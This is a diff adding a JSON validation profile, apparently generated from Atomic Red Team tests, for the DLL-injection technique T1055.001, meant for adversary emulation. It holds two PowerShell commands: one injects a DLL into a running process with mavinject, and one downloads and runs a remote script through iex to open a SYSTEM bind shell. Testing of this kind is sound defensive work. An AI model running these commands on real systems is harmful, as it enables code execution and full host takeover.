@@ -1,0 +1,32 @@
+{
+  "profile_id": "profile_t1055_001",
+  "name": "T1055.001: Process Injection: Dynamic-link Library Injection",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1055.001.",
+  "technique_ids": [
+    "T1055.001"
+  ],
+  "chain_sequence": [
+    1,
+    2
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1055.001",
+      "technique_name": "Process Injection: Dynamic-link Library Injection",
+      "name": "Process Injection via mavinject.exe",
+      "auto_generated_guid": "74496461-11a1-4982-b439-4d87a550d254",
+      "executor": "powershell",
+      "command": "$mypid = #{process_id}\nmavinject $mypid /INJECTRUNNING \"#{dll_payload}\"\nStop-Process -processname notepad\n"
+    },
+    {
+      "technique_id": "T1055.001",
+      "technique_name": "Process Injection: Dynamic-link Library Injection",
+      "name": "WinPwn - Get SYSTEM shell - Bind System Shell using UsoClient DLL load technique",
+      "auto_generated_guid": "8b56f787-73d9-4f1d-87e8-d07e89cbc7f5",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/UsoDLL/Get-UsoClientDLLSystem.ps1')"
+    }
+  ]
+}
